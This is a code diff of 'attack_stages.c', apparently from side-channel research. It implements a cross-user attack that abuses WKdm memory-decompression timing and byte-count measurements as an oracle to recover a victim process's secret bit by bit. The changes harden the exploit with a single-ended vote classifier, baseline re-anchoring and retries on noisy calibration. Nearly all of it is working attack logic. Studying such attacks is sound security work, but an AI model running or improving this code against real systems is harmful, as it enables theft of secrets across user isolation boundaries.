@@ -1,4 +1,4 @@
-/* attack_stages.c — Cross-UID WKdm decompression-oracle stages.
+/* attack_stages.c - Cross-UID WKdm decompression-oracle stages.
  *
  * Mirrors the structure of compression-side attack_stages.c. The oracle
  * primitives differ (we observe the bytes_used drop on decompression rather
@@ -6,9 +6,9 @@
  * the same DP change-making (solver.h) and binary-search FindPrefix.
  *
  * Oracle flow per classification round (classify_decomp_diff):
- *   1. Send reference prefix (guaranteed NOMATCH) → wait → trigger READ →
+ *   1. Send reference prefix (guaranteed NOMATCH) -> wait -> trigger READ ->
  *      record cumulative bytes_used drop ref_cumul.
- *   2. Send candidate prefix → wait → trigger READ → record cand_cumul.
+ *   2. Send candidate prefix -> wait -> trigger READ -> record cand_cumul.
  *   3. diff = cand_cumul - ref_cumul cancels the victim's code/stack
  *      footprint C; classify by sign.
  */
@@ -32,29 +32,17 @@ static int g_verbose = 0;
  * classification it cancels and only acts as a sanity bound. */
 static int64_t g_victim_footprint = 0;
 
-/* Stage 1 tunables. */
-#define STAGE1_BIT9_PASSES 2
-#define STAGE1_PROGRESS_INTERVAL 100
-
-/* Stage 2 tunables — names mirror compression-side CAL_*. */
-#define STAGE2_EXACT_SUFFIX     0x42u
+/* Stage 2 / calibration tunables (decompression-specific). */
 #define STAGE2_PARTIAL_SUFFIX   0x49u
-#define STAGE2_LOWER_CANDIDATE_COUNT 512u
-#define STAGE2_PROGRESS_INTERVAL 128
-
-/* Calibration / FindPrefix tunables (mirror compression-side CAL_*). */
-#define CAL_MAX_TARGET    680   /* max filler bits (k=5 groups = 20 words = 80 bytes) */
-#define CAL_DENSE_MIN     100   /* target below this is in sparse DP region */
-#define CAL_N_RETRIES     20    /* max attempts per oracle query */
-#define CAL_MIN_VOTES     5     /* minimum samples for median / majority vote */
-#define CAL_MAX_FILLER    32    /* max filler words in any decomposition */
+#define STAGE2_FILLER_ATTEMPTS  3
+#define CAL_MIN_VOTES           5     /* minimum samples for median / majority vote */
 
 /* Data-page contribution sanity bounds (bytes). Below: page wasn't compressed
  * yet (still resident); above: background noise contaminated the measurement. */
 #define CAL_MIN_DATA_BYTES   64
 #define CAL_MAX_DATA_BYTES   1024
 
-#define DROP_POLL_NS         (10000000ULL)   /* 10 ms — decompression takes ~20 us */
+#define DROP_POLL_NS         (10000000ULL)   /* 10 ms - decompression takes ~20 us */
 #define SETTLE_NS            (500000L)       /* 500 us settle for data page to fault in */
 #define DRAIN_NS             (2000000L)      /* 2 ms drain in-flight kernel events */
 
@@ -140,9 +128,9 @@ static int classify_decomp_diff(const attack_ctx_t* ctx, pressure_t* p,
     if (cand_cumul == INT64_MIN) return CLASSIFY_UNKNOWN;
 
     /* Guard A: implausibly small cumul means the data page wasn't compressed
-     * (only code/stack decompressed) — skip and retry.
+     * (only code/stack decompressed) - skip and retry.
      * Guard B: implausibly large |diff| means a background event fired during
-     * one of the two measurements — drop the sample so a noise spike can't
+     * one of the two measurements - drop the sample so a noise spike can't
      * push the vote count to a false NOMATCH. A legitimate diff is in
      * {-(nomatch_delta - match_delta), 0}, so we cap at one nomatch_delta. */
     int64_t min_valid = (int64_t)match_delta;
@@ -170,8 +158,75 @@ static int classify_decomp_diff(const attack_ctx_t* ctx, pressure_t* p,
   return CLASSIFY_UNKNOWN;
 }
 
+/* Vote on diff = cand - ref: +1 MATCH (diff == -gap), -1 NOMATCH (diff == 0), 0 skip. */
+static int classify_window(int64_t diff, int match_delta, int nomatch_delta) {
+  int64_t gap = (int64_t)(nomatch_delta - match_delta);
+  if (diff >= -gap - gap / 2 && diff < -gap / 2) return 1;
+  if (diff >= -gap / 4 && diff <= gap / 4) return -1;
+  return 0;
+}
+
+#define SE_REANCHOR_SKIPS 2   /* consecutive skips before re-measuring ref_prefix */
+#define SE_CONFIRM_MARGIN 2   /* differential vote lead required to confirm a MATCH */
+
+/*
+ * Single-ended classification: one poll per vote against a stored NOMATCH
+ * baseline *ref (C + nomatch_delta). The baseline is re-measured from
+ * ref_prefix after SE_REANCHOR_SKIPS skips in a row. A MATCH is confirmed with
+ * classify_decomp_diff before it is returned.
+ */
+static int classify_decomp_single(const attack_ctx_t* ctx, pressure_t* p,
+                                  const uint32_t* probe_prefix, int probe_len,
+                                  const uint32_t* ref_prefix, int64_t* ref,
+                                  int retries, int match_delta, int nomatch_delta,
+                                  int decision_margin, uint64_t comp_wait_ns) {
+  int match_votes = 0, nomatch_votes = 0, skips = 0;
+  int required_lead = decision_margin + (decision_margin == 0);
+
+  assert(probe_len <= VICTIM_POS);
+
+  for (int r = 0; r < retries; r++) {
+    const uint32_t* send = skips >= SE_REANCHOR_SKIPS ? ref_prefix : probe_prefix;
+    if (attacker_send_prefix(ctx->sock_fd, send, (uint16_t)probe_len) < 0)
+      return CLASSIFY_UNKNOWN;
+    int64_t cumul = poll_decomp_cumul(ctx->sock_fd, p, comp_wait_ns);
+    if (cumul == INT64_MIN) return CLASSIFY_UNKNOWN;
+
+    if (send == ref_prefix) {
+      if (cumul >= (int64_t)match_delta) *ref = cumul;
+      skips = 0;
+      continue;
+    }
+
+    int vote = classify_window(cumul - *ref, match_delta, nomatch_delta);
+    if (g_verbose)
+      fprintf(stderr, "[verbose] se r=%d: ref=%lld cand=%lld -> %s\n", r, (long long)*ref,
+              (long long)cumul, vote > 0 ? "MATCH" : vote < 0 ? "NOMATCH" : "SKIP");
+    if (vote == 0) { skips++; continue; }
+    skips = 0;
+
+    if (vote > 0) match_votes++;
+    else          nomatch_votes++;
+
+    if (match_votes >= nomatch_votes + required_lead) {
+      int conf = classify_decomp_diff(ctx, p, probe_prefix, probe_len, ref_prefix, retries,
+                                      match_delta, nomatch_delta, SE_CONFIRM_MARGIN, comp_wait_ns);
+      if (conf != CLASSIFY_MATCH) {
+        /* Rejected MATCH means a stale baseline, re-anchor before returning. */
+        if (attacker_send_prefix(ctx->sock_fd, ref_prefix, (uint16_t)probe_len) < 0)
+          return CLASSIFY_UNKNOWN;
+        int64_t r2 = poll_decomp_cumul(ctx->sock_fd, p, comp_wait_ns);
+        if (r2 != INT64_MIN && r2 >= (int64_t)match_delta) *ref = r2;
+      }
+      return conf;
+    }
+    if (nomatch_votes >= match_votes + required_lead) return CLASSIFY_NOMATCH;
+  }
+  return CLASSIFY_UNKNOWN;
+}
+
 /* =========================================================================
- * Stage 1 — recover upper 23 bits
+ * Stage 1 - recover upper 23 bits
  * ========================================================================= */
 
 #define STAGE1_BIT9_MASK   0x200u
@@ -211,7 +266,7 @@ static void build_stage1_group_candidates(uint32_t* candidates, uint32_t group, 
  * read() and decompresses its code and stack pages alongside the data page.
  * Total drop = victim_footprint_C + data_page_size.
  *
- * Measure C by sending a known NOMATCH probe (group=0, upper22 < 16 — a real
+ * Measure C by sending a known NOMATCH probe (group=0, upper22 < 16 - a real
  * secret with upper22 >= 16 cannot match) and observing the drop.
  *   C = median(drop) - ATTACK_NOMATCH_DELTA
  * ========================================================================= */
@@ -327,6 +382,9 @@ int run_stage1(const attack_ctx_t* ctx, pressure_t* p, int retries, int decision
     generate_stage1_filler(single_probe, STAGE1_PROBE_LEN, bit9);
     memcpy(ref_probe, single_probe, sizeof(ref_probe));
 
+    int64_t group_ref  = g_victim_footprint + ATTACK_NOMATCH_DELTA;
+    int64_t single_ref = g_victim_footprint + ATTACK_NOMATCH_DELTA;
+
     for (uint32_t group_idx = 0; group_idx < group_count && !result->found; group_idx++) {
       uint32_t group = group_lo + group_idx;
 
@@ -337,22 +395,22 @@ int run_stage1(const attack_ctx_t* ctx, pressure_t* p, int retries, int decision
       result->groups_tested++;
       result->stats.candidates_tested += ATTACK_MULTI_K;
 
-      int group_res = classify_decomp_diff(ctx, p,
+      int group_res = classify_decomp_single(ctx, p,
                                            group_probe, STAGE1_PROBE_LEN,
-                                           group_ref_probe,
+                                           group_ref_probe, &group_ref,
                                            retries, ATTACK_MATCH_DELTA, ATTACK_NOMATCH_DELTA,
                                            decision_margin, comp_wait_ns);
 
       /* On UNKNOWN, refresh footprint and retry once with double retries.
-       * UNKNOWN means too many SKIPs (page-not-compressed) or split votes —
+       * UNKNOWN means too many SKIPs (page-not-compressed) or split votes -
        * a fresh calibration plus more samples usually resolves it without
        * mistaking a real MATCH for NOMATCH and skipping the group. */
       if (group_res == CLASSIFY_UNKNOWN) {
         LOG_WARN("Group classification UNKNOWN at group=0x%X bit9=%d; retrying\n", group, bit9);
         calibrate_victim_footprint(ctx, p, comp_wait_ns);
-        group_res = classify_decomp_diff(ctx, p,
+        group_res = classify_decomp_single(ctx, p,
                                          group_probe, STAGE1_PROBE_LEN,
-                                         group_ref_probe,
+                                         group_ref_probe, &group_ref,
                                          retries * 2, ATTACK_MATCH_DELTA, ATTACK_NOMATCH_DELTA,
                                          decision_margin, comp_wait_ns);
       }
@@ -368,9 +426,9 @@ int run_stage1(const attack_ctx_t* ctx, pressure_t* p, int retries, int decision
 
           result->stats.candidates_tested++;
 
-          int single_res = classify_decomp_diff(ctx, p,
+          int single_res = classify_decomp_single(ctx, p,
                                                 single_probe, STAGE1_PROBE_LEN,
-                                                ref_probe,
+                                                ref_probe, &single_ref,
                                                 retries, ATTACK_MATCH_DELTA, ATTACK_NOMATCH_DELTA,
                                                 decision_margin, comp_wait_ns);
           if (single_res == CLASSIFY_MATCH) {
@@ -402,7 +460,7 @@ int run_stage1(const attack_ctx_t* ctx, pressure_t* p, int retries, int decision
 }
 
 /* =========================================================================
- * Stage 2 — recover lower 9 bits via FindPrefix calibration
+ * Stage 2 - recover lower 9 bits via FindPrefix calibration
  * =========================================================================
  * Uses the same DP change-making as compression (solver.h's prefix_decompose
  * + build_prefix_filler). The oracle primitive (cal_measure_data_bytes)
@@ -449,7 +507,7 @@ static size_t cal_measure_chunks(const attack_ctx_t *ctx, pressure_t *p,
 }
 
 /* Send length for filler-calibration probes. Always send a fixed total of
- * CAL_MAX_FILLER+1 words, zero-padded between filler and probe — this resets
+ * CAL_MAX_FILLER+1 words, zero-padded between filler and probe - this resets
  * the page positions [filler_len .. CAL_SEND_LEN-1] so measurements aren't
  * contaminated by stale content from a previous probe. */
 #define CAL_SEND_LEN (CAL_MAX_FILLER + 1)
@@ -474,7 +532,7 @@ static size_t measure_target_chunks(const attack_ctx_t *ctx, pressure_t *p,
 
 /*
  * Find nearest decomposable target to `mid` within (lo, hi). Searches the
- * sequence mid+0, mid±2, mid±4, ..., mid±18 and returns the first hit.
+ * sequence mid+0, mid+/-2, mid+/-4, ..., mid+/-18 and returns the first hit.
  * Returns -1 if none found.
  */
 static int find_feasible_near(int mid, int lo, int hi) {
@@ -526,7 +584,7 @@ static int find_filler(const attack_ctx_t *ctx, pressure_t *p,
                        uint32_t *filler_out, calibration_t *cal) {
   memset(cal, 0, sizeof(*cal));
 
-  /* Refresh C — Stage 1 leaves it stale. */
+  /* Refresh C - Stage 1 leaves it stale. */
   calibrate_victim_footprint(ctx, p, comp_wait_ns);
 
   int queries = 2;
@@ -588,8 +646,13 @@ int run_stage2(const attack_ctx_t* ctx, pressure_t* p, int retries, int decision
    * convention. With low9=0 in solver.h's filler this only affects collision
    * resistance, not measured deltas. */
   int filler_bit9 = !recovered_bit9;
-  int cal_rc = find_filler(ctx, p, probe, 1, stage2_bucket, filler_bit9,
-                           comp_wait_ns, filler_words, &result->calibration);
+  int cal_rc = -1;
+  /* Retry: a single noisy footprint calibration must not abort Stage 2. */
+  for (int attempt = 1; attempt <= STAGE2_FILLER_ATTEMPTS && cal_rc < 0; attempt++) {
+    cal_rc = find_filler(ctx, p, probe, 1, stage2_bucket, filler_bit9,
+                         comp_wait_ns, filler_words, &result->calibration);
+    if (cal_rc < 0) LOG_WARN("find_filler attempt %d/%d failed\n", attempt, STAGE2_FILLER_ATTEMPTS);
+  }
   result->stats.calibration_s = (double)(now_ns() - cal_start) / 1e9;
   if (cal_rc < 0) return -1;
 
@@ -607,19 +670,20 @@ int run_stage2(const attack_ctx_t* ctx, pressure_t* p, int retries, int decision
   memset(ref_prefix,   0, sizeof(ref_prefix));
   memcpy(probe_prefix, filler_words, (size_t)filler_len * sizeof(uint32_t));
   memcpy(ref_prefix,   filler_words, (size_t)filler_len * sizeof(uint32_t));
-  /* Reference: same upper23 as secret, different lower9 → PARTIAL at VICTIM_POS
-   * → nomatch_delta. C cancels in (cand_cumul - ref_cumul). */
+  /* Reference: same upper23 as secret, different lower9 -> PARTIAL at VICTIM_POS
+   * -> nomatch_delta. C cancels in (cand_cumul - ref_cumul). */
   ref_prefix[CAL_MAX_FILLER] = stage2_upper | STAGE2_PARTIAL_SUFFIX;
 
   uint64_t stage2_start = now_ns();
+  int64_t s2_ref = g_victim_footprint + result->calibration.nomatch_delta;
 
   for (uint32_t lower = 0; lower < STAGE2_LOWER_CANDIDATE_COUNT && !result->found; lower++) {
     uint32_t candidate = stage2_upper | lower;
     probe_prefix[CAL_MAX_FILLER] = candidate;
     result->stats.candidates_tested++;
 
-    int class_res = classify_decomp_diff(ctx, p, probe_prefix, CAL_SEND_LEN, ref_prefix,
-                                         retries, result->calibration.match_delta,
+    int class_res = classify_decomp_single(ctx, p, probe_prefix, CAL_SEND_LEN, ref_prefix,
+                                         &s2_ref, retries, result->calibration.match_delta,
                                          result->calibration.nomatch_delta,
                                          decision_margin, comp_wait_ns);
 
